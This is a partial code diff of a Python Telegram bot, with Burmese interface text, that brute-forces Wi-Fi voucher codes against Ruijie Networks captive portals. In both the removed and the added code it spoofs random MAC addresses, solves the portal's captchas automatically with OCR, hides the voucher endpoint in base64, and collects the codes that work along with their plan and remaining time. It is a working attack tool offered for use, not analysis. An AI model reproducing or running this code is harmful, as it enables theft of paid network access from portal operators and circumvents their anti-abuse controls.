-            log.error(f"[github] update failed, requeueing {len(items)} items: {e}")
-            for item in items:
-                await SUCCESS_CODE.put(item)
-
-# ── Session recheck scheduler ─────────────────────────────────────────────
-async def session_recheck_scheduler():
-    while True:
-        await asyncio.sleep(SESSION_RECHECK_INTERVAL)
-        for cid, data in list(user_data.items()):
-            url = data.get('session_url')
-            if not url:
-                continue
             try:
-                log.info(f"[session_recheck] checking chat {cid}…")
-                ok = await check_session_url(url)
-                if not ok:
-                    log.warning(f"[session_recheck] session invalid for chat {cid}")
-                    try:
-                        await bot.send_message(
-                            cid,
-                            "⚠️ သင့် Session URL သက်တမ်းကုန်သွားပါပြီ။ /setup ဖြင့် အသစ်ထည့်ပါ။"
-                        )
-                    except:
-                        pass
-                    task_data = scan_tasks.get(cid)
-                    if task_data:
-                        task_data["stop"] = True
-                        if not task_data["task"].done():
-                            task_data["task"].cancel()
-                else:
-                    log.info(f"[session_recheck] session valid for chat {cid} ✓")
-            except Exception as e:
-                log.debug(f"[session_recheck] error for {cid}: {e}")
+                await bot.edit_message_text(
+                    chat_id=chat_id, message_id=progress_msg.message_id, text=text
+                )
+            except Exception:
+                try:
+                    new_msg = await bot.send_message(chat_id, text)
+                    progress_msg.message_id = new_msg.message_id
+                except Exception as err:
+                    print(f"Progress error: {err}")
 
-# ═══════════════════════════════════════════════════════════════════════════
-# Bot commands
-# ═══════════════════════════════════════════════════════════════════════════
-
-@bot.message_handler(commands=['start'])
-async def start(message):
-    await bot.reply_to(
-        message,
-        "Bot စတင်ပါပြီ။ /help ဖြင့် အသုံးပြုနည်းကြည့်ပါ။\n\n🛡️ Updated: 2026-10-19"
-    )
-
-@bot.message_handler(commands=['help'])
-async def help_cmd(message):
-    help_text = (
-        "📚 **Command လမ်းညွှန်** (Updated: 2026-10-19)\n\n"
-        "၁။ **Setup**:\n"
-        "   /setup <url>\n"
-        "   (portal-mm-as, portal-as, portal-eu URL)\n\n"
-        "၂။ **ရှာဖွေခြင်း**:\n"
-        "   /brute <mode> <length> [target]\n"
-        "   Mode:\n"
-        "     1 = ဂဏန်းသီးသန့် (0-9)\n"
-        "     2 = အင်္ဂလိပ်စာလုံးအသေး (a-z)\n"
-        "     3 = အင်္ဂလိပ်စာလုံးအကြီး (A-Z)\n"
-        "     4 = စာလုံးအကြီး+အသေး (a-zA-Z)\n"
-        "     5 = စာလုံး+ဂဏန်း (a-z, 0-9)\n"
-        "   ဥပမာ: /brute 1 6 5\n\n"
-        "၃။ /status        – အခြေအနေကြည့် (Admin only)\n"
-        "၄။ /stop          – ရပ်တန့်ခြင်း\n"
-        "၅။ /resume        – ဆက်ရှာဖွေခြင်း\n"
-        "၆။ /saved         – ရလဒ်ကြည့်ခြင်း\n"
-        "၇။ /delete\\_saved – ရလဒ်ဖျက်ခြင်း\n"
-        "၈။ /recheck       – Success codes ပြန်စစ်ခြင်း\n"
-        "၉။ /notify        – Notification ON/OFF\n"
-        "၁၀။ /testbalance  – Balance စစ်ခြင်း (Admin only)\n\n"
-        "🛡️ **2026-10-19 Security Updates Applied**\n"
-        "✅ Signed WiFiDog URL (sign=) fix applied"
-    )
-    await bot.reply_to(message, help_text, parse_mode="Markdown")
-
-@bot.message_handler(commands=['setup'])
-async def handle_setup(message):
-    args = message.text.split(maxsplit=1)
-    if len(args) < 2:
-        await bot.reply_to(
-            message,
-            "အသုံးပြုနည်း:\n"
-            "/setup your_session_url\n\n"
-            "ဥပမာ:\n"
-            "https://portal-mm-as.ruijienetworks.com/...\n"
-            "https://portal-as.ruijienetworks.com/...\n"
-            "https://portal-eu.ruijienetworks.com/..."
+        # Completed
+        found       = len(success_texts.get(chat_id, []))
+        finish_text = (
+            f"🔍Scanning Completed\n\n"
+            f"📦Checked : {checked:,}" + (f"/{total:,}" if total else "") +
+            f"\n✅ Success code hit: {found}\n📊Progress : 100%\n[██████████████████]"
         )
-        return
-
-    url          = args[1].strip()
-    portal_config, portal_name = get_portal_config(url)
-    is_wifidog   = 'wifidog' in url.lower() or 'stage=portal' in url.lower()
-    is_signed    = 'sign=' in url
-
-    await bot.reply_to(
-        message,
-        f"Session URL စစ်ဆေးနေပါသည်…\n"
-        f"🌐 Portal: {portal_name}\n"
-        f"🔏 Signed URL: {'Yes' if is_signed else 'No'}"
-    )
-
-    if await check_session_url(url):
-        cid = message.chat.id
-        user_data[cid] = {
-            'session_url':  url,
-            'portal_type':  portal_name,
-            'is_wifidog':   is_wifidog,
-            'is_signed':    is_signed,
-        }
-        for d in (success_texts, limited_texts, last_scan_params,
-                  pending_brute, success_messages, limited_messages):
-            d.pop(cid, None)
-
         try:
-            results, sha = await get_file_content("result.json")
-            if str(cid) in results:
-                del results[str(cid)]
-                await update_file_content("result.json", results, sha, f"Clear codes for {cid}")
-        except Exception as e:
-            log.error(f"[setup] GitHub clear error: {e}")
-
-        wifidog_note = "\n📡 WiFiDog Portal detected" if is_wifidog else ""
-        signed_note  = "\n🔏 Signed URL (MAC replace disabled)" if is_signed else ""
-        await bot.reply_to(
-            message,
-            f"✅ Session URL သိမ်းဆည်းပြီးပါပြီ။\n"
-            f"🌐 Portal: {portal_name}{wifidog_note}{signed_note}\n\n"
-            f"/brute ဖြင့် စတင်ပါ။"
-        )
-    else:
-        await bot.reply_to(
-            message,
-            "❌ Session URL မှားယွင်းနေပါသည်။ URL ကို ပြန်စစ်ပါ။"
-        )
-
-@bot.message_handler(commands=['brute'])
-async def brute(message):
-    args = message.text.split()
-    if len(args) < 3:
-        await bot.reply_to(
-            message,
-            "အသုံးပြုနည်း:\n"
-            "/brute <mode> <length> [target]\n\n"
-            "Mode:\n"
-            "  1 = ဂဏန်းသီးသန့် (0-9)\n"
-            "  2 = အင်္ဂလိပ်စာလုံးအသေး (a-z)\n"
-            "  3 = အင်္ဂလိပ်စာလုံးအကြီး (A-Z)\n"
-            "  4 = စာလုံးအကြီး+အသေး (a-zA-Z)\n"
-            "  5 = စာလုံး+ဂဏန်း (a-z, 0-9)\n\n"
-            "ဥပမာ:\n"
-            "/brute 1 6 5\n/brute 2 6\n/brute 5 8 10"
-        )
-        return
-
-    try:
-        mode   = int(args[1])
-        length = int(args[2])
-        target = int(args[3]) if len(args) > 3 else None
-        if mode not in range(1, 6):
-            await bot.reply_to(message, "❌ Mode သည် 1-5 အတွင်းဖြစ်ရပါမည်။"); return
-        if not (1 <= length <= 12):
-            await bot.reply_to(message, "❌ Length သည် 1-12 အတွင်းဖြစ်ရပါမည်။"); return
-        if target is not None and target < 1:
-            await bot.reply_to(message, "❌ Target သည် 1 ထက်ကြီးရပါမည်။"); return
-    except ValueError:
-        await bot.reply_to(message, "❌ Mode, Length, Target များသည် ဂဏန်းဖြစ်ရပါမည်။")
-        return
-
-    chat_id = message.chat.id
-    if chat_id not in user_data or 'session_url' not in user_data[chat_id]:
-        await bot.reply_to(message, "/setup ဖြင့် Session URL ထည့်ပါ။")
-        return
-
-    if chat_id in last_scan_params:
-        markup = InlineKeyboardMarkup()
-        markup.add(
-            InlineKeyboardButton("Resume", callback_data="resume_scan"),
-            InlineKeyboardButton("New Scan", callback_data="new_scan")
-        )
-        pending_brute[chat_id] = {"mode": mode, "length": length, "target": target, "plan_filters": []}
-        prev = last_scan_params[chat_id]
-        await bot.reply_to(
-            message,
-            f"ယခင် scan ရပ်ထားသည် (mode: {prev['mode']}, length: {prev.get('length','?')}, target: {prev['target']}).\n"
-            "ပြန်စမလား၊ အသစ်စမလား?",
-            reply_markup=markup
-        )
-        return
-
-    await start_brute_scan(chat_id, mode, length, target, message)
-
-async def start_brute_scan(chat_id, mode, length, target,
-                           original_message, plan_filters=None):
-    plan_filters  = plan_filters or []
-    filter_note   = f" | Filter: {' / '.join(plan_filters)}" if plan_filters else ""
-    progress_msg  = await bot.send_message(chat_id, f"Preparing…{filter_note}")
-    scan_id       = str(uuid.uuid4())
-
-    task = asyncio.create_task(
-        run_bruteforce(
-            mode, length, chat_id, user_data[chat_id]['session_url'],
-            scan_id, target,
-            message=original_message,
-            progress_msg=progress_msg,
-            plan_filters=plan_filters,
-        )
-    )
-    scan_tasks[chat_id] = {"task": task, "stop": False, "scan_id": scan_id}
-    success_messages.pop(chat_id, None)
-    limited_messages.pop(chat_id, None)
-
-@bot.message_handler(commands=['stop'])
-async def stop_scan(message):
-    chat_id = message.chat.id
-    data    = scan_tasks.get(chat_id)
-    if data:
-        data["stop"] = True
-        if not data["task"].done():
-            data["task"].cancel()
-        await bot.reply_to(message, "Scan ရပ်ထားပါသည်။ ပြန်စလိုပါက /resume ကိုသုံးပါ။")
-    else:
-        await bot.reply_to(message, "ရပ်ရန် scan မရှိပါ။")
-
-@bot.message_handler(commands=['resume'])
-async def resume_scan(message):
-    chat_id = message.chat.id
-    if chat_id not in last_scan_params:
-        await bot.reply_to(message, "ယခင်ရပ်ထားသော scan မရှိပါ။")
-        return
-    params = last_scan_params.pop(chat_id)
-    await start_brute_scan(
-        chat_id, params['mode'], params.get('length', 6),
-        params['target'], message,
-        plan_filters=params.get('plan_filters', [])
-    )
-    await bot.reply_to(message, "ယခင် scan ပြန်စပါပြီ။")
-
-@bot.callback_query_handler(func=lambda call: call.data in ["resume_scan", "new_scan"])
-async def handle_resume_callback(call):
-    chat_id = call.message.chat.id
-    await bot.answer_callback_query(call.id)
-
-    if call.data == "resume_scan":
-        if chat_id not in last_scan_params:
-            await bot.edit_message_text("Resume လုပ်ရန် scan မရှိပါ။",
-                                        chat_id=chat_id, message_id=call.message.message_id)
-            return
-        params = last_scan_params.pop(chat_id)
-        await bot.edit_message_text("ယခင် scan ပြန်စပါပြီ။",
-                                    chat_id=chat_id, message_id=call.message.message_id)
-        await start_brute_scan(
-            chat_id, params['mode'], params.get('length', 6),
-            params['target'], call.message,
-            plan_filters=params.get('plan_filters', [])
-        )
-    else:
-        if chat_id in pending_brute:
-            params = pending_brute.pop(chat_id)
-            last_scan_params.pop(chat_id, None)
-            await bot.edit_message_text("Scan အသစ်စတင်ပါပြီ။",
-                                        chat_id=chat_id, message_id=call.message.message_id)
-            await start_brute_scan(
-                chat_id, params['mode'], params.get('length', 6),
-                params['target'], call.message,
-                plan_filters=params.get('plan_filters', [])
+            await bot.edit_message_text(
+                chat_id=chat_id, message_id=progress_msg.message_id, text=finish_text
             )
-        else:
-            await bot.edit_message_text("Command ထပ်မံပေးပို့ပါ။",
-                                        chat_id=chat_id, message_id=call.message.message_id)
-
-@bot.message_handler(commands=['saved'])
-async def saved_codes(message):
-    chat_id = message.chat.id
-    success = success_texts.get(chat_id, [])
-    limited = limited_texts.get(chat_id, [])
-    if not success and not limited:
-        await bot.reply_to(message, "ရှာတွေ့ထားသော code မရှိသေးပါ။")
-        return
-
-    parts = []
-    if success:
-        parts.append(f"✅ **Success Codes** ({len(success)})")
-        for item in success:
-            line = f"`{item['code']}` – ⏳ {item.get('plan','N/A')}"
-            if item.get('usage','N/A') != 'N/A':
-                line += f"\n   📊 Usage: {item['usage']}"
-            if item.get('quota','N/A') != 'N/A':
-                line += f"\n   💾 Quota: {item['quota']}"
-            if item.get('expire','N/A') != 'N/A':
-                line += f"\n   📅 Expire: {item['expire']}"
-            if item.get('portal','N/A') != 'N/A':
-                line += f"\n   🌐 Portal: {item['portal']}"
-            parts.append(line)
-            parts.append("")
-    if limited:
-        parts.append(f"\n⚠️ **Limited Codes** ({len(limited)})")
-        parts.extend(limited)
-
-    full_text = "\n".join(parts)
-    if len(full_text) > TG_MAX_LEN:
-        for i in range(0, len(full_text), TG_MAX_LEN):
-            await bot.send_message(chat_id, full_text[i:i+TG_MAX_LEN], parse_mode="Markdown")
-    else:
-        await bot.reply_to(message, full_text, parse_mode="Markdown")
-
-@bot.message_handler(commands=['delete_saved'])
-async def delete_saved(message):
-    chat_id = message.chat.id
-    for d in (success_texts, limited_texts, success_messages, limited_messages):
-        d.pop(chat_id, None)
-    try:
-        results, sha = await get_file_content("result.json")
-        if str(chat_id) in results:
-            del results[str(chat_id)]
-            await update_file_content("result.json", results, sha, f"Clear codes for {chat_id}")
-    except Exception as e:
-        log.error(f"[delete_saved] Error: {e}")
-    await bot.reply_to(message, "🗑️ Saved codes များအားလုံးဖျက်ပြီးပါပြီ။")
-
-@bot.message_handler(commands=['notify'])
-async def toggle_notify(message):
-    chat_id = message.chat.id
-    notify_setting[chat_id] = not notify_setting.get(chat_id, DEFAULT_NOTIFY)
-    state = "ON" if notify_setting[chat_id] else "OFF"
-    await bot.reply_to(message, f"Notify: {state}")
-
-@bot.message_handler(commands=['recheck'])
-async def recheck(message):
-    chat_id = message.chat.id
-    if chat_id not in user_data or 'session_url' not in user_data[chat_id]:
-        await bot.reply_to(message, "/setup ဖြင့် Session URL ထည့်ပါ။")
-        return
-    success = success_texts.get(chat_id, [])
-    if not success:
-        await bot.reply_to(message, "Recheck လုပ်ရန် success code မရှိပါ။")
-        return
-
-    await bot.reply_to(message, "Success codes များကို ပြန်လည်စစ်ဆေးနေပါသည်…")
-
-    new_success = []
-    removed_expired = []
-    removed_invalid = []
-
-    for item in success:
-        code   = item["code"]
-        expire = item.get("expire", "N/A")
-        if is_expired(expire):
-            removed_expired.append(code)
-            continue
-        recode = await perform_check(
-            user_data[chat_id]['session_url'], code, chat_id,
-            recheck=True, message=message
-        )
-        (new_success if recode else removed_invalid).append(item if recode else code)
-
-    success_texts[chat_id] = new_success
-
-    try:
-        results, sha = await get_file_content("result.json")
-        cid_str     = str(chat_id)
-        if cid_str in results:
-            kept = {i["code"] for i in new_success}
-            results[cid_str] = [r for r in results[cid_str] if r.get("code") in kept]
-            await update_file_content("result.json", results, sha, f"Recheck cleanup for {chat_id}")
-    except Exception as e:
-        log.error(f"[recheck] GitHub sync error: {e}")
-
-    msg_parts = []
-    if new_success:
-        msg_parts.append(f"✅ Still Valid ({len(new_success)}):\n" +
-                         "\n".join([i["code"] for i in new_success]))
-    if removed_expired:
-        msg_parts.append(f"⏰ Expired (removed) ({len(removed_expired)}):\n" +
-                         "\n".join(removed_expired))
-    if removed_invalid:
-        inv_codes = [c if isinstance(c, str) else c["code"] for c in removed_invalid]
-        msg_parts.append(f"❌ Invalid (removed) ({len(inv_codes)}):\n" +
-                         "\n".join(inv_codes))
-    if not msg_parts:
-        msg_parts.append("Recheck ပြီးပါပြီ၊ success code တစ်ခုမျှမကျန်ပါ။")
-
-    await bot.reply_to(message, _truncate("\n\n".join(msg_parts)))
-
-@bot.message_handler(commands=['status'])
-async def status(message):
-    if str(message.chat.id) != ADMIN_ID:
-        await bot.reply_to(message, "No Permission")
-        return
-    active_scans = sum(1 for d in scan_tasks.values() if not d["task"].done())
-    uptime       = int(time.monotonic() - _start_time)
-    h, rem       = divmod(uptime, 3600)
-    m, s         = divmod(rem, 60)
-
-    sem_info = "N/A"
-    if _voucher_sem is not None:
-        try:
-            used     = CONCURRENCY - _voucher_sem._value
-            sem_info = f"{used}/{CONCURRENCY}"
         except Exception:
-            sem_info = f"?/{CONCURRENCY}"
+            await bot.send_message(chat_id, finish_text)
 
-    wifidog_count = sum(1 for d in user_data.values() if d.get('is_wifidog', False))
-    signed_count  = sum(1 for d in user_data.values() if d.get('is_signed', False))
+        await send_success_file(chat_id)
 
-    await bot.reply_to(
-        message,
-        f"📊 Bot Status (Updated: 2026-10-19)\n\n"
-        f"⏱ Uptime: {h}h {m}m {s}s\n"
-        f"🔍 Active Scans: {active_scans}\n"
-        f"👥 Sessions Loaded: {len(user_data)}\n"
-        f"📡 WiFiDog Sessions: {wifidog_count}\n"
-        f"🔏 Signed URL Sessions: {signed_count}\n"
-        f"⚡ Concurrency Limit: {CONCURRENCY}\n"
-        f"🔒 Semaphore In-Use: {sem_info}\n"
-        f"📦 Batch Size: {BATCH_SIZE}\n"
-        f"📨 Queued Success: {SUCCESS_CODE.qsize()}\n"
-        f"🌐 Default Portal: {DEFAULT_PORTAL}\n"
-        f"🔁 Session Recheck: {SESSION_RECHECK_INTERVAL//60}min\n"
-        f"🛡️ Captcha Retry: {CAPTCHA_RETRY}\n"
-        f"🔄 Max Attempts: {MAX_ATTEMPTS}"
-    )
+    finally:
+        # Stop captcha pool filler
+        if _filler_task and not _filler_task.done():
+            _filler_task.cancel()
+            try:
+                await _filler_task
+            except asyncio.CancelledError:
+                pass
+        _captcha_pool = None
 
-@bot.message_handler(commands=['testbalance'])
-async def testbalance(message):
-    if str(message.chat.id) != ADMIN_ID:
-        await bot.reply_to(message, "No Permission")
-        return
-    chat_id = message.chat.id
+        await send_success_file(chat_id)
+        scan_tasks.pop(chat_id, None)
+        success_messages.pop(chat_id, None)
+        success_texts.pop(chat_id, None)
+        limited_messages.pop(chat_id, None)
+        limited_texts.pop(chat_id, None)
+        global active_scans_count, active_scans_lock
+        async with active_scans_lock:
+            active_scans_count = max(0, active_scans_count - 1)
 
-    targets = [
-        {
-            "chat_id":    cid,
-            "code":       item["code"],
-            "session_id": item["session_id"],
-            "plan":       item.get("plan",   "N/A"),
-            "portal":     item.get("portal", "N/A"),
-        }
-        for cid, items in success_texts.items()
-        for item in items
+# ───────────────────────────────────────────────────────────
+# Session / Captcha helpers
+# ───────────────────────────────────────────────────────────
+def get_mac():
+    fb  = random.choice([0x02, 0x06, 0x0A, 0x0E])
+    mac = [fb] + [random.randint(0x00, 0xFF) for _ in range(5)]
+    return ':'.join(f'{x:02x}' for x in mac)
+
+def replace_mac(url, new_mac):
+    return re.sub(r'(?<=mac=)[^&]+', new_mac, url)
+
+async def get_session_id(sess, session_url, previous_session_id=None):
+    mac        = get_mac()
+    session_url = replace_mac(session_url, new_mac=mac)
+    headers = {
+        'accept':       'text/html,application/xhtml+xml,*/*;q=0.8',
+        'user-agent':   'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
+        'cookie':       ('sensorsdata2015jssdkcross=%7B%22distinct_id%22%3A%2219e0ddbd9f2152-'
+                         '0df941f2efc6b08-4c657b58-1327104-19e0ddbd9f3a60%22%7D'),
+    }
+    try:
+        async with sess.get(session_url, headers=headers, allow_redirects=True) as req:
+            m = re.search(r"[?&]sessionId=([a-zA-Z0-9]+)", str(req.url))
+            return m.group(1) if m else previous_session_id
+    except Exception:
+        return previous_session_id
+
+_ocr = ddddocr.DdddOcr(show_ad=False)
+
+def _ocr_sync(image_bytes):
+    nparr = np.frombuffer(image_bytes, np.uint8)
+    img   = cv2.imdecode(nparr, cv2.IMREAD_COLOR)
+    if img is None:
+        return None
+    # 2× upscale — OCR accuracy တိုးသည်
+    img  = cv2.resize(img, None, fx=2, fy=2, interpolation=cv2.INTER_CUBIC)
+    gray = cv2.cvtColor(img, cv2.COLOR_BGR2GRAY)
+    # Denoise
+    gray = cv2.fastNlMeansDenoising(gray, h=10)
+    # Sharpen
+    kernel = np.array([[0,-1,0],[-1,5,-1],[0,-1,0]])
+    gray   = cv2.filter2D(gray, -1, kernel)
+    # Otsu threshold
+    blur  = cv2.GaussianBlur(gray, (3, 3), 0)
+    _, th = cv2.threshold(blur, 0, 255, cv2.THRESH_BINARY + cv2.THRESH_OTSU)
+    # Morphological close — ကျိုးတဲ့ stroke ချိတ်ဆက်ရန်
+    k  = cv2.getStructuringElement(cv2.MORPH_RECT, (2, 2))
+    th = cv2.morphologyEx(th, cv2.MORPH_CLOSE, k)
+    _, bf = cv2.imencode('.png', th)
+    return _ocr.classification(bf.tobytes()).upper()
+
+async def Captcha_Text(image_bytes):
+    return await asyncio.to_thread(_ocr_sync, image_bytes)
+
+async def Captcha_Image(sess, session_id):
+    headers = {
+        'authority':    'portal-as.ruijienetworks.com',
+        'accept':       'image/*,*/*;q=0.8',
+        'user-agent':   'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36',
+    }
+    params = {'sessionId': session_id, '_t': str(time.time())}
+    async with sess.get(
+        'https://portal-as.ruijienetworks.com/api/auth/captcha/image',
+        params=params, headers=headers
+    ) as req:
+        return await req.read()
+
+async def Varify_Captcha(sess, session_id, text):
+    headers = {
+        'authority':    'portal-as.ruijienetworks.com',
+        'accept':       '*/*',
+        'content-type': 'application/json',
+        'origin':       'https://portal-as.ruijienetworks.com',
+        'user-agent':   'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36',
+    }
+    async with sess.post(
+        'https://portal-as.ruijienetworks.com/api/auth/captcha/verify',
+        headers=headers,
+        json={'sessionId': session_id, 'authCode': text}
+    ) as req:
+        data = await req.json()
+        print(f"[Captcha] authCode={text} success={data.get('success')}")
+        return session_id if data.get("success") else None
+
+# ───────────────────────────────────────────────────────────
+# Captcha pool — background pre-solver
+# ───────────────────────────────────────────────────────────
+async def _solve_one_captcha(pool, session_url):
+    """Solve one captcha and push to pool."""
+    try:
+        async with aiohttp.ClientSession(
+            connector=_connector,
+            connector_owner=False,
+            cookie_jar=aiohttp.CookieJar(),
+            timeout=aiohttp.ClientTimeout(total=15),
+        ) as ts:
+            sid = await get_session_id(ts, session_url)
+            if not sid: return
+            for _ in range(10):
+                try:
+                    img  = await Captcha_Image(ts, sid)
+                    text = await Captcha_Text(img)
+                    if text and await Varify_Captcha(ts, sid, text):
+                        try:
+                            pool.put_nowait((sid, text))
+                        except asyncio.QueueFull:
+                            pass
+                        return
+                except Exception:
+                    continue
+    except Exception:
+        pass
+
+async def _fill_captcha_pool(pool, session_url, scan_id, chat_id):
+    """Background task — keeps captcha pool full."""
+    global _captcha_sem
+    while True:
+        cur = scan_tasks.get(chat_id)
+        if not cur or cur.get("scan_id") != scan_id or cur.get("stop"):
+            return
+        needed = CAPTCHA_POOL_SIZE - pool.qsize()
+        if needed > 0:
+            tasks = [
+                asyncio.create_task(_solve_one_captcha(pool, session_url))
+                for _ in range(min(needed, CAPTCHA_SOLVERS))
+            ]
+            await asyncio.gather(*tasks, return_exceptions=True)
+        else:
+            await asyncio.sleep(0.05)
+
+async def _solve_captcha_once(session_url):
+    """Solve one captcha on-demand (for recheck mode)."""
+    async with aiohttp.ClientSession(
+        connector=_connector,
+        connector_owner=False,
+        cookie_jar=aiohttp.CookieJar(),
+        timeout=aiohttp.ClientTimeout(total=20),
+    ) as ts:
+        sid = await get_session_id(ts, session_url)
+        if not sid: return None, None
+        for _ in range(10):
+            try:
+                img  = await Captcha_Image(ts, sid)
+                text = await Captcha_Text(img)
+                if text and await Varify_Captcha(ts, sid, text):
+                    return sid, text
+            except Exception:
+                continue
+    return None, None
+
+# ───────────────────────────────────────────────────────────
+# Core voucher check  (pool-based — 1 HTTP request per code)
+# ───────────────────────────────────────────────────────────
+POST_URL = base64.b64decode(
+    b'aHR0cHM6Ly9wb3J0YWwtYXMucnVpamllbmV0d29ya3MuY29tL2FwaS9hdXRoL3ZvdWNoZXIvP2xhbmc9ZW5fVVM='
+).decode()
+
+_VOUCHER_HEADERS = {
+    "authority":    "portal-as.ruijienetworks.com",
+    "accept":       "*/*",
+    "content-type": "application/json",
+    "origin":       "https://portal-as.ruijienetworks.com",
+    "user-agent":   ("Mozilla/5.0 (Linux; Android 12; K) "
+                     "AppleWebKit/537.36 Chrome/139.0.0.0 Mobile Safari/537.36"),
+}
+
+async def perform_check(session_url, code, chat_id, scan_id=None,
+                        recheck=False, message=None):
+    if not recheck:
+        cur = scan_tasks.get(chat_id)
+        if not cur or cur.get("scan_id") != scan_id:
+            return
+
+    # ── Get captcha ──────────────────────────────────────
+    if recheck:
+        # On-demand solve for recheck
+        session_id, auth_code = await _solve_captcha_once(session_url)
+        if not session_id:
+            return
+    else:
+        # Pull pre-solved captcha from pool (fast path)
+        pool = _captcha_pool
+        if pool is None:
+            return
+        try:
+            session_id, auth_code = await asyncio.wait_for(pool.get(), timeout=8.0)
+        except asyncio.TimeoutError:
+            return None
+
+    # ── Single voucher POST ──────────────────────────────
+    response = None
+    try:
+        async with aiohttp.ClientSession(
+            connector=_connector,
+            connector_owner=False,
+            cookie_jar=aiohttp.CookieJar(),
+            timeout=aiohttp.ClientTimeout(total=12),
+        ) as ts:
+            async with ts.post(
+                POST_URL,
+                json={"accessCode": code, "sessionId": session_id,
+                      "apiVersion": 1,    "authCode":  auth_code},
+                headers=_VOUCHER_HEADERS,
+            ) as req:
+                response = await req.text()
+    except Exception as e:
+        print(f"[voucher] {e}")
+        return None
+
+    if not response:
+        return None
+
+    if 'request limited' in response:
+        return None  # captcha pool filler ကသစ်ဖြည့်မည်
+
+    # ── SUCCESS ──────────────────────────────────────────
+    if 'logonUrl' in response:
+        if recheck:
+            return code
+
+        expire_date, _ = await Code_Expires_Date(session_id)
+
+        success_texts.setdefault(chat_id, []).append(f"🎫 {code}\n   {expire_date}")
+
+        current = user_data.setdefault(chat_id, {}).get('current_display_codes', [])
+        current.append(f"🎫 {code}\n   {expire_date}")
+        code_line = "\n\n".join(current)
+
+        await SUCCESS_CODE.put({"chat_id": chat_id, "code": code})
+
+        if message:
+            try:
+                if chat_id not in success_messages or len(code_line) > 4000:
+                    sent = await bot.send_message(
+                        message.chat.id, f"Success Codes:\n\n🎫 {code}\n   {expire_date}"
+                    )
+                    success_messages[chat_id]              = sent.message_id
+                    user_data[chat_id]['current_display_codes'] = [f"🎫 {code}\n   {expire_date}"]
+                else:
+                    try:
+                        await bot.edit_message_text(
+                            chat_id=message.chat.id,
+                            message_id=success_messages[chat_id],
+                            text=f"Success Codes:\n\n{code_line}"
+                        )
+                        user_data[chat_id]['current_display_codes'] = current
+                    except Exception:
+                        sent = await bot.send_message(
+                            message.chat.id, f"Success Codes:\n\n🎫 {code}\n   {expire_date}"
+                        )
+                        success_messages[chat_id]              = sent.message_id
+                        user_data[chat_id]['current_display_codes'] = [f"🎫 {code}\n   {expire_date}"]
+            except Exception as e:
+                print(f"Success message error: {e}")
+
+    # ── LIMITED ──────────────────────────────────────────
+    elif 'STA' in response:
+        limited_texts.setdefault(chat_id, []).append(code)
+        limited_line = "\n".join(limited_texts[chat_id])
+        if message:
+            try:
+                if chat_id not in limited_messages:
+                    sent = await bot.send_message(message.chat.id, f"Limited Codes:\n\n{limited_line}")
+                    limited_messages[chat_id] = sent.message_id
+                else:
+                    try:
+                        await bot.edit_message_text(
+                            chat_id=message.chat.id,
+                            message_id=limited_messages[chat_id],
+                            text=f"Limited Codes:\n\n{limited_line}"
+                        )
+                    except Exception:
+                        sent = await bot.send_message(message.chat.id, f"Limited Codes:\n\n{limited_line}")
+                        limited_messages[chat_id] = sent.message_id
+            except Exception as e:
+                print(f"Limited message error: {e}")
+
+# ───────────────────────────────────────────────────────────
+# Balance / expiry helpers
+# ───────────────────────────────────────────────────────────
+def Minute_to_Hour(total_minutes):
+    if total_minutes == 'Unknown':
+        return 'Unknown'
+    try:
+        mins    = int(total_minutes)
+        hours   = mins // 60
+        rem_min = mins % 60
+        if hours > 0 and rem_min > 0:
+            return f"{hours}h {rem_min}m"
+        elif hours > 0:
+            return f"{hours}h"
+        else:
+            return f"{rem_min}m"
+    except Exception:
+        return 'Unknown'
+
+async def Code_Expires_Date(active_id):
+    paths = [
+        f'https://portal-as.ruijienetworks.com/api/macc2/balance/getBalance/{active_id}',
+        f'https://portal-as.ruijienetworks.com/api/macc/balance/getBalance/{active_id}',
+        f'https://portal-as.ruijienetworks.com/api/maccauth/balance/getBalance/{active_id}',
+        f'https://portal-as.ruijienetworks.com/api/auth/balance/getBalance/{active_id}',
     ]
+    headers = {
+        'authority':        'portal-as.ruijienetworks.com',
+        'accept':           'application/json, text/javascript, */*; q=0.01',
+        'user-agent':       'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
+        'x-requested-with': 'XMLHttpRequest',
+    }
+    async with aiohttp.ClientSession(
+        connector=_connector, connector_owner=False,
+        cookie_jar=aiohttp.CookieJar(),
+        timeout=aiohttp.ClientTimeout(total=10)
+    ) as fs:
+        for url in paths:
+            try:
+                async with fs.get(url, headers=headers) as req:
+                    if req.status == 200:
+                        respond = await req.json()
+                        if respond.get('success'):
+                            result     = respond.get('result', {})
+                            raw_mins   = result.get('totalMinutes') or result.get('remainingMinutes') or 'Unknown'
+                            profile    = result.get('profileName', 'Unknown')
+                            totaltime  = Minute_to_Hour(raw_mins)
+                            return f"📋 Plan: {profile} | ⏳ Time: {totaltime}", raw_mins
+            except Exception as e:
+                print(f"[Code_Expires_Date] {e}")
+    return "📋 Plan: Unknown | ⏳ Time: Unknown", 'Unknown'
 
-    if not targets:
-        await bot.reply_to(message, "⚠️ Success code မရှိသေးပါ။")
-        return
-
-    await bot.reply_to(message, f"🔍 Testing balance for {len(targets)} code(s)…")
-
-    for t in targets[:3]:
-        portal_name   = t.get("portal", DEFAULT_PORTAL)
-        portal_config = PORTAL_CONFIGS.get(portal_name, PORTAL_CONFIGS[DEFAULT_PORTAL])
-        balance_info  = await get_balance(t["session_id"], portal_config)
-        result = (
-            f"🎯 Code: `{t['code']}`\n"
-            f"🔑 Session ID: `{t['session_id']}`\n"
-            f"🌐 Portal: {portal_name}\n"
-            f"⏳ Time: {balance_info.get('time',   'N/A')}\n"
-            f"📊 Usage: {balance_info.get('usage',  'N/A')}\n"
-            f"💾 Quota: {balance_info.get('quota',  'N/A')}\n"
-            f"📋 Plan: {balance_info.get('plan',   'N/A')}\n"
-            f"📅 Expire: {balance_info.get('expire', 'N/A')}"
-        )
-        await bot.send_message(chat_id, result, parse_mode="Markdown")
-
-# ── Polling ───────────────────────────────────────────────────────────────
+# ───────────────────────────────────────────────────────────
+# Polling  (timeout fix — request_timeout > timeout)
+# ───────────────────────────────────────────────────────────
 async def start_polling():
     backoff = 5
     while True:
         try:
-            await bot.infinity_polling(timeout=20, request_timeout=20)
+            await bot.infinity_polling(
+                timeout=45,          # long-poll wait (Telegram holds connection)
+                request_timeout=55,  # aiohttp timeout — MUST be > timeout
+                interval=0,
+            )
             return
